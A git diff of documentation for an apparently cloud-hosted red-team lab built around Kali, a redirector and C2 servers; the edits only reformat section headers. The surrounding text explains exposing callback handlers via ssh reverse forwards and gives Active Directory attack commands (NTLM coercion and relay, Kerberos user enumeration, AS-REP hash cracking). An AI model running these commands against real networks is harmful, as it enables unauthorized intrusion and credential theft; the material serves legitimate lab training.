@@ -101,7 +101,7 @@ Total install time is roughly 8-12 minutes. The script is idempotent, safe to re
 
 > **[GIF PLACEHOLDER]:** Terminal recording of `sudo install-kali-tools` running from `apt update` through the per-package install loop to the final summary line "All curated tools installed." Should be ~30 seconds long; speed up apt output if needed.
 
-### What's in the lineup
+### - What's in the lineup
 
 Twenty-one packages, weighted toward Active Directory enumeration and attack. `metasploit-framework` is intentionally **not** in the list, exploitation flows through the C2 servers in this lab. Web app testing tools beyond `gobuster` (Burp, sqlmap, nikto) are similarly left out so you can install them on demand when needed.
 
@@ -162,7 +162,7 @@ This is the most common reason operators reach for the redirector when working f
 > [!IMPORTANT]
 > Read the [Two operating modes](#two-operating-modes-of-the-redirector) section below before opening any port. The guidance differs significantly between **closed environments** (HTB / VulnLab / Proving Grounds via OpenVPN) and **public internet mode**. The wrong move in public mode exposes an unauthenticated handler to the internet.
 
-### Two Operating Modes of the Redirector
+### - Two Operating Modes of the Redirector
 
 The redirector runs in one of two modes depending on `enable_external_vpn` in tfvars:
 
@@ -175,7 +175,7 @@ In **public mode**, the AWS Security Group is the hard outer boundary, only 80 a
 
 The rest of this section assumes **closed environment** mode. If you genuinely need a custom callback port in public mode (rare), see [Public mode escape hatch](#public-mode-escape-hatch) at the bottom.
 
-### Anatomy of the Tunnel
+### - Anatomy of the Tunnel
 
 The redirector terminates the OpenVPN tunnel; the CTF target sees the redirector's `tun0` IP as the source. To get a callback from the target to your handler on Kali, you need to publish a port on `tun0` that forwards to Kali.
 
@@ -185,7 +185,7 @@ Three reasonable patterns:
 2. **Run the handler on Kali, expose it via `ssh -R`:** Listener stays on Kali (where your project files live), but the inbound port is published on the redirector's tun0 interface. Best when you want session control on Kali and the handler integrates with other tooling there.
 3. **Run the handler on Kali, expose it via iptables DNAT:** Persistent forwarder. Not part of v0.3, deferred. Use pattern 2 instead.
 
-### Pattern: SSH Reverse Forward (Kali → Redirector)
+### - Pattern: SSH Reverse Forward (Kali → Redirector)
 
 The redirector's sshd is configured with `GatewayPorts clientspecified`, which means a remote forward bound to a non-localhost address is opt-in per command:
 
@@ -212,7 +212,7 @@ ssh admin@redirector "ip -4 -o addr show tun0 | awk '{print \$4}'"
 
 > **[GIF PLACEHOLDER]:** Terminal recording with two side-by-side panes: left pane shows `ssh -R` from Kali, right pane shows `ss -tlnp | grep 4444` on the redirector confirming the listener is bound on `0.0.0.0:4444` (or tun0:4444). Ten seconds, illustrates the tunnel coming up.
 
-### Tunnel Hygiene
+### - Tunnel Hygiene
 
 Operational discipline matters more here than architecture:
 
@@ -222,7 +222,7 @@ Operational discipline matters more here than architecture:
 - **Rotate ports per engagement:** Don't reuse `4444` for every box. The next operator scanning the range will find it; so will the wrong target if your tunnel survives between sessions.
 - **Tear down explicitly:** `ssh -O exit -R '*:4444:localhost:4444' admin@redirector` from a control-master session, or just kill the screen session: `screen -S callback -X quit`. Then verify with `ss -tlnp` that the listener is gone.
 
-### Public Mode Escape Hatch
+### - Public Mode Escape Hatch
 
 If the redirector is in public internet mode and you genuinely need a non-HTTP callback (recommend pause and reconsider, Mythic / Sliver / Havoc almost certainly cover the case better):
 
@@ -244,7 +244,7 @@ If the redirector is in public internet mode and you genuinely need a non-HTTP c
 
 </summary>
 
-### BloodHound collection
+### - BloodHound collection
 
 ```bash
 # From Kali, against an AD domain target reachable through the lab
@@ -255,7 +255,7 @@ scp <user>@kali:~/*.zip .
 
 `bloodhound.py` is the ingestor; the visualization GUI runs on the operator's local laptop, not on the Kali box. Saves ~500 MB of disk and avoids needing a desktop session for what's a local viewing task.
 
-### Coerced auth + relay (AD)
+### - Coerced auth + relay (AD)
 
 ```bash
 # Tab 1: relay listener
@@ -270,7 +270,7 @@ coercer coerce -u <user> -p <password> -t <victim-ip> -l <kali-ip>
 
 The `mitm6` + `coercer` + `ntlmrelayx` chain is one of the most common AD attack paths in modern training labs. All three are pre-installed by `install-kali-tools`.
 
-### Kerberos pre-auth attack
+### - Kerberos pre-auth attack
 
 ```bash
 kerbrute userenum --dc <dc-ip> -d <domain.local> /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
@@ -291,7 +291,7 @@ hashcat -m 18200 asreproasted.hash /usr/share/seclists/Passwords/Common-Credenti
 
 </summary>
 
-### `install-kali-tools` reports failed packages
+### - `install-kali-tools` reports failed packages
 
 A handful of Kali packages occasionally fail because of upstream rolling releases. The script does not abort on per-package failures, it reports the failed list and exits with a non-zero status so automation can detect it. Re-run the script after a few hours; a stuck package usually clears with the next mirror sync.
 
@@ -301,15 +301,15 @@ sudo install-kali-tools 2>&1 | tee /tmp/install.log
 apt-cache policy <package-name>
 ```
 
-### MOTD banner shows wrong mode
+### - MOTD banner shows wrong mode
 
 The banner reads `kali_deployment_mode` from the time of provisioning. If you ran `kali-go-gui` to convert post-deploy, the converter rewrites the banner. If it didn't, edit `/etc/update-motd.d/99-kali-mode` directly, change `Mode: HEADLESS` to `Mode: GUI`.
 
-### Can't SSH as `kali`
+### - Can't SSH as `kali`
 
 Expected. The user-data script renames `kali` to `admin` so all Linux lab hosts share the same SSH user. Use `ssh admin@kali` (from another lab host) or the Guacamole **Kali (SSH)** connection.
 
-### XRDP connection in Guacamole shows "connection refused" after running `kali-go-gui`
+### - XRDP connection in Guacamole shows "connection refused" after running `kali-go-gui`
 
 `xrdp.service` may not have come up cleanly. From an SSH session:
 
@@ -321,7 +321,7 @@ sudo ss -tlnp | grep 3389
 
 If port 3389 is not bound, check `/var/log/xrdp.log` and `/var/log/xrdp-sesman.log`.
 
-### `ssh -R` reports `Failed to bind` on the redirector
+### - `ssh -R` reports `Failed to bind` on the redirector
 
 `GatewayPorts clientspecified` requires the explicit bind address syntax: `ssh -R '*:4444:localhost:4444'` or `ssh -R 'tun0:4444:localhost:4444'`. Plain `ssh -R 4444:localhost:4444` will silently bind to localhost only and fail to receive external traffic.
 
